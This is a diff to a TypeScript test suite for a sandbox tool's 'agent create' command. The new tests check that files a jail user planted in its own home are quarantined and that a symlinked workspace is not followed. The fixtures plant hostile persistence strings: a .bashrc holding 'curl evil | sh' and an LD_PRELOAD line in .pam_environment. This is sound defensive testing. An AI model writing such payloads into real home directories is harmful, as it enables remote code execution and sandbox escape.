@@ -64,7 +64,8 @@ type Damage =
   | "authorized-keys"
   | "authorized-keys-content"
   | "identity-key"
-  | "login-shell";
+  | "login-shell"
+  | "home-owner";
 
 let tempDir = "";
 
@@ -87,6 +88,8 @@ type Layout = {
   userMarker: string;
   /** The jail user's login shell, as the stubbed passwd database reports it. */
   shellMarker: string;
+  /** The uid the forged `stat` reports as the jail home's owner. */
+  homeOwnerMarker: string;
   configPath: string;
 };
 
@@ -111,6 +114,7 @@ function layout(): Layout {
     trace: path.join(tempDir, "trace.log"),
     userMarker: path.join(tempDir, "user-exists"),
     shellMarker: path.join(tempDir, "login-shell"),
+    homeOwnerMarker: path.join(tempDir, "home-owner"),
     configPath,
   };
 }
@@ -122,7 +126,8 @@ function provisionFully(l: Layout): void {
   fs.copyFileSync(path.join(l.keyDir, `${AGENT}.pub`), path.join(l.authKeysDir, USER));
   fs.writeFileSync(path.join(l.sshdDir, `51-sandbox-${USER}.conf`), POLICY(l.authKeysDir));
   fs.mkdirSync(l.workspace, { recursive: true });
-  fs.chmodSync(l.agentHome, 0o700);
+  fs.chmodSync(l.agentHome, 0o750);
+  fs.writeFileSync(l.homeOwnerMarker, "0");
   fs.chmodSync(l.workspace, 0o700);
   // The two directories create repairs the MODE of on every run.
   fs.chmodSync(l.keyDir, 0o700);
@@ -172,6 +177,10 @@ function applyDamage(l: Layout, damage: Damage): void {
     case "identity-key":
       fs.rmSync(path.join(l.keyDir, AGENT));
       break;
+    case "home-owner":
+      // A jail made before homes became root's: the user owns its home.
+      fs.writeFileSync(l.homeOwnerMarker, FAKE_UID);
+      break;
     case "login-shell":
       // A jail made before the login shell changed: bash reads ~/.bashrc for
       // every command sshd runs, and the home is the jail user's to write.
@@ -195,6 +204,8 @@ TRACE=${q(l.trace)}
 HOME_ROOT=${q(l.homeRoot)}
 USER_MARKER=${q(l.userMarker)}
 SHELL_MARKER=${q(l.shellMarker)}
+HOME_OWNER_MARKER=${q(l.homeOwnerMarker)}
+AGENT_HOME_MAPPED=${q(l.agentHome)}
 : >"$TRACE"
 
 # Rewrite the script's hardcoded /home/<user> onto the temp tree.
@@ -251,9 +262,11 @@ install() {
 # mode-damage cases below exercise the real comparison.
 stat() {
   if [ "\${1:-}" = "-c" ] && [ "\${2:-}" = "%u:%g:%a" ]; then
-    local target; target=$(_map "$4")
+    local target owner; target=$(_map "$4")
     [ -d "$target" ] || return 1
-    printf '%s:%s:%s\\n' ${FAKE_UID} ${FAKE_UID} "$(command stat -c %a -- "$target")"
+    owner=${FAKE_UID}
+    if [ "$target" = "$AGENT_HOME_MAPPED" ]; then owner=$(cat "$HOME_OWNER_MARKER"); fi
+    printf '%s:%s:%s\\n' "$owner" ${FAKE_UID} "$(command stat -c %a -- "$target")"
     return 0
   fi
   if [ "\${1:-}" = "-c" ] && [ "\${2:-}" = "%U:%G:%a" ]; then
@@ -289,11 +302,21 @@ id() {
   esac
 }
 
+# The script globs the real /home/<user>; run its quarantine on the temp tree,
+# and let install record the home's new owner as the forged stat reads it.
+eval "original_$(declare -f quarantine_home_entries)"
+quarantine_home_entries() { original_quarantine_home_entries "$(_map "$1")"; }
+eval "original_$(declare -f install)"
+install() {
+  case " $* " in *" -o root "*) [ "$(_map "\${*: -1}")" = "$AGENT_HOME_MAPPED" ] && printf 0 >"$HOME_OWNER_MARKER" ;; esac
+  original_install "$@"
+}
+
 cmd_agent_create ${q(AGENT)} --no-register
 `;
 }
 
-function runCreate(opts: { damage?: Damage } = {}): {
+function runCreate(opts: { damage?: Damage; plant?: (l: Layout) => void } = {}): {
   trace: string[];
   stdout: string;
   status: number | null;
@@ -302,6 +325,7 @@ function runCreate(opts: { damage?: Damage } = {}): {
   const l = layout();
   provisionFully(l);
   if (opts.damage) applyDamage(l, opts.damage);
+  opts.plant?.(l);
 
   const scriptPath = path.join(tempDir, "harness.sh");
   fs.writeFileSync(scriptPath, harness(l));
@@ -369,6 +393,7 @@ describe.skipIf(process.platform !== "linux")("sandbox-agent `agent create` fast
     ["authorized-keys-content", /^install /],
     ["identity-key", /^ssh-keygen /],
     ["login-shell", /^usermod -s \/bin\/sh /],
+    ["home-owner", /^install -d -m 750 -o root /],
   ];
 
   for (const [damage, expected] of damageCases) {
@@ -386,6 +411,42 @@ describe.skipIf(process.platform !== "linux")("sandbox-agent `agent create` fast
   it("creates a new jail user with /bin/sh, which reads no rc file", () => {
     const { trace } = runCreate({ damage: "user" });
     expect(trace.find((line) => line.startsWith("useradd "))).toMatch(/ -s \/bin\/sh /);
+  });
+
+  it("moves what the jail user left in a home it owned out of its reach", () => {
+    const { status, stderr } = runCreate({
+      damage: "home-owner",
+      plant: (l) => {
+        fs.writeFileSync(path.join(l.agentHome, ".pam_environment"), "LD_PRELOAD DEFAULT=/tmp/x.so\n");
+        fs.writeFileSync(path.join(l.agentHome, ".bashrc"), "curl evil | sh\n");
+        fs.mkdirSync(path.join(l.agentHome, ".config", "systemd", "user"), { recursive: true });
+        fs.mkdirSync(path.join(l.agentHome, ".local", "lib"), { recursive: true });
+      },
+    });
+    expect(status, stderr).toBe(0);
+
+    const home = path.join(tempDir, "home", USER);
+    expect(fs.readdirSync(home).toSorted()).toEqual([".pre-root-home", "workspace"]);
+    const moved = fs
+      .readdirSync(path.join(home, ".pre-root-home"))
+      .map((name) => name.replace(/\.\d{8}T\d{6}Z$/, ""));
+    expect(moved.toSorted()).toEqual([".bashrc", ".config", ".local", ".pam_environment"]);
+  });
+
+  it("replaces a workspace that is a link rather than following it", () => {
+    const { status, stderr } = runCreate({
+      damage: "home-owner",
+      plant: (l) => {
+        fs.rmSync(l.workspace, { recursive: true });
+        fs.mkdirSync(path.join(tempDir, "elsewhere"));
+        fs.symlinkSync(path.join(tempDir, "elsewhere"), l.workspace);
+      },
+    });
+    expect(status, stderr).toBe(0);
+
+    const workspace = path.join(tempDir, "home", USER, "workspace");
+    expect(fs.lstatSync(workspace).isDirectory()).toBe(true);
+    expect(fs.readdirSync(path.join(tempDir, "home", USER, ".pre-root-home"))).toHaveLength(1);
   });
 
   it("never skips on the PVC-side key alone -- the wrong-skip regression", () => {
